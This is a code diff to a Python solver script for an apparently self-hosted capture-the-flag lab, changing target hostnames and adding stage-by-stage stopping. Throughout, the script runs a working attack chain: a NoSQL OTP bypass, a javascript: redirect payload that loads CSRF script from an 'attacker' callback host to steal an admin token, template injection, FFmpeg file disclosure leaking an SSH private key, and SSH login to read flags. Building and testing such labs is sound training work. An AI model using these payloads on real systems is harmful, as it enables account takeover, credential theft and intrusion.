@@ -1,4 +1,5 @@
 #!/usr/bin/env python3
+import argparse
 import http.server
 import io
 import json
@@ -17,9 +18,9 @@ import paramiko
 import requests
 from playwright.sync_api import sync_playwright
 
-API = "http://internal-api.graph.trytopwn.test"
-SPA = "http://internal.graph.trytopwn.test"
-PUBLIC = "http://graph.trytopwn.test"
+API = "http://internal-api.graph.ttp"
+SPA = "http://internal.graph.ttp"
+PUBLIC = "http://graph.ttp"
 CALLBACK_HOST = "attacker"
 CALLBACK_PORT = 8088
 MANIFEST = json.loads(Path("/opt/test/manifest.json").read_text())["flags"]
@@ -191,7 +192,34 @@ def recv_until(channel, marker, timeout=10):
     return buffer
 
 
+def verify_direct_ip_registration(email):
+    with sync_playwright() as playwright:
+        browser = playwright.chromium.launch(
+            headless=True,
+            executable_path=os.environ.get("PLAYWRIGHT_CHROMIUM_EXECUTABLE", "/usr/bin/chromium"),
+            args=["--no-sandbox", "--disable-dev-shm-usage", "--disable-gpu"]
+        )
+        page = browser.new_page()
+        page.goto(SPA + "/register", wait_until="domcontentloaded")
+        page.locator("#reg-email").wait_for(timeout=15000)
+        page.locator("#reg-email").fill(email)
+        with page.expect_response(
+            lambda response: response.url == API + "/api/code" and response.request.method == "POST"
+        ):
+            page.get_by_role("button", name="Send verification code").click()
+        require("Code sent" in page.locator("body").inner_text(),
+                "Direct-IP registration page could not request an OTP")
+        browser.close()
+
+
 def main():
+    global API, SPA, PUBLIC
+    parser = argparse.ArgumentParser()
+    parser.add_argument("--through", choices=("account", "admin_console", "user", "root"), default="root")
+    args = parser.parse_args()
+    if args.through == "account":
+        target_ip = socket.gethostbyname("graph.ttp")
+        API = SPA = PUBLIC = "http://" + target_ip
     flags = MANIFEST
     require(set(flags) == {"account", "admin_console", "user", "root"}, "Manifest keys are incorrect")
     for name, value in flags.items():
@@ -206,7 +234,7 @@ def main():
         wait_for_http(PUBLIC + "/")
         for internal_port in (27017, 8080, 9851):
             try:
-                probe = socket.create_connection(("graph.trytopwn.test", internal_port), timeout=1.5)
+                probe = socket.create_connection(("graph.ttp", internal_port), timeout=1.5)
                 probe.close()
                 raise AssertionError("Internal service unexpectedly reachable directly: " + str(internal_port))
             except OSError:
@@ -227,7 +255,7 @@ def main():
 
         # Complete the real registration flow, then test an ordinary invalid
         # OTP followed by the native MongoDB operator-object verification flaw.
-        email = "student@graph.trytopwn.test"
+        email = "student@graph.ttp"
         username = "student"
         password = "GraphLab!2026-Student"
         code_response = requests.post(API + "/api/code", json={"email": email}, timeout=10).json()
@@ -255,24 +283,35 @@ def main():
             )
             context = browser.new_context()
             page = context.new_page()
+            if args.through == "account":
+                page.goto(SPA + "/register", wait_until="domcontentloaded")
+                page.locator("#reg-email").wait_for(timeout=15000)
+                page.locator("#reg-email").fill(email)
+                with page.expect_response(lambda response: response.url == API + "/api/code" and response.request.method == "POST"):
+                    page.get_by_role("button", name="Send verification code").click()
+                require("Code sent" in page.locator("body").inner_text(), "Direct-IP registration page could not request an OTP")
             page.goto(SPA + "/login", wait_until="domcontentloaded")
             page.locator("#email").fill(email)
             page.locator("#password").fill(password)
             page.locator("#login-submit").click()
             page.wait_for_url("**/dashboard", timeout=20000)
 
-            inbox = page.evaluate("""async () => {
-              const r = await fetch('http://internal-api.graph.trytopwn.test/graphql', {
+            inbox = page.evaluate("""async (api) => {
+              const r = await fetch(api + '/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({query:'query { inbox { id text } }'})
               });
               return r.json();
-            }""")
+            }""", API)
             require(flags["account"] in json.dumps(inbox), "Account Flag was not present in the private Inbox")
+            if args.through == "account":
+                print("[PASS] Account Registration completed from a clean target")
+                browser.close()
+                return
 
             me = page.evaluate("""async () => {
-              const r = await fetch('http://internal-api.graph.trytopwn.test/graphql', {
+              const r = await fetch('http://internal-api.graph.ttp/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({query:'query { me { admin adminToken } }'})
@@ -284,7 +323,7 @@ def main():
 
 
             tasks = page.evaluate("""async () => {
-              const r = await fetch('http://internal-api.graph.trytopwn.test/graphql', {
+              const r = await fetch('http://internal-api.graph.ttp/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({
@@ -297,7 +336,7 @@ def main():
             require("errors" not in tasks and tasks["data"]["tasks"], "Could not discover the review user's task record")
 
             missing_tasks = page.evaluate("""async () => {
-              const r = await fetch('http://internal-api.graph.trytopwn.test/graphql', {
+              const r = await fetch('http://internal-api.graph.ttp/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({
@@ -324,7 +363,7 @@ def main():
             }
             callback_state.csrf_body = (
                 "var xhr=new XMLHttpRequest();" +
-                "xhr.open('POST','http://internal-api.graph.trytopwn.test/graphql',true);" +
+                "xhr.open('POST','http://internal-api.graph.ttp/graphql',true);" +
                 "xhr.withCredentials=true;" +
                 "xhr.setRequestHeader('Content-Type','text/plain');" +
                 "xhr.send(" + json.dumps(json.dumps(csrf_body, separators=(",", ":"))) + ");"
@@ -333,12 +372,12 @@ def main():
             redirect_js = "javascript:document.write('<script src=\\\"http://" + CALLBACK_HOST + ":" + str(CALLBACK_PORT) + "/csrf.js\\\"><\\/script>')"
             malicious_link = PUBLIC + "/?redirect=" + urllib.parse.quote(redirect_js, safe=":")
             sent = page.evaluate("""async ({link}) => {
-              const r = await fetch('http://internal-api.graph.trytopwn.test/graphql', {
+              const r = await fetch('http://internal-api.graph.ttp/graphql', {
                 method: 'POST', credentials: 'include',
                 headers: {'Content-Type':'application/json'},
                 body: JSON.stringify({
                   query:'mutation Send($to:String!,$text:String!){sendMessage(to:$to,text:$text){id}}',
-                  variables:{to:'larry@graph.trytopwn.test',text:link}
+                  variables:{to:'larry@graph.ttp',text:link}
                 })
               });
               return r.json();
@@ -362,6 +401,10 @@ def main():
             notice.wait_for(timeout=15000)
             notice_text = notice.first.inner_text()
             require(flags["admin_console"] in notice_text, "Admin Console private notice did not contain the fixed release Flag")
+            if args.through == "admin_console":
+                print("[PASS] Operations Review completed from a clean target")
+                browser.close()
+                return
             print("[PASS] account registration, private Inbox Flag, NoSQL OTP bypass and GraphQL introspection")
             print("[PASS] redirect/XSS + CSRF + AngularJS CSTI recovered a dynamic adminToken")
             print("[PASS] Admin Sign-in and Admin Console frontend returned the fixed admin_console Flag")
@@ -395,7 +438,7 @@ def main():
             ssh = paramiko.SSHClient()
             ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
             ssh.connect(
-                hostname="graph.trytopwn.test",
+                hostname="graph.ttp",
                 port=22,
                 username="user",
                 pkey=private_key,
@@ -408,6 +451,11 @@ def main():
             _stdin, stdout, _stderr = ssh.exec_command("cat /home/user/user.txt")
             user_flag = stdout.read().decode().strip()
             require(user_flag == flags["user"], "SSH user Flag did not match the release Manifest")
+            if args.through == "user":
+                print("[PASS] Media Processing completed from a clean target")
+                ssh.close()
+                browser.close()
+                return
             print("[PASS] real FFmpeg concat/subfile HLS path disclosed the SSH key and SSH returned the User Flag")
 
             # Analyze the compiled target ELF and exploit its unchecked message
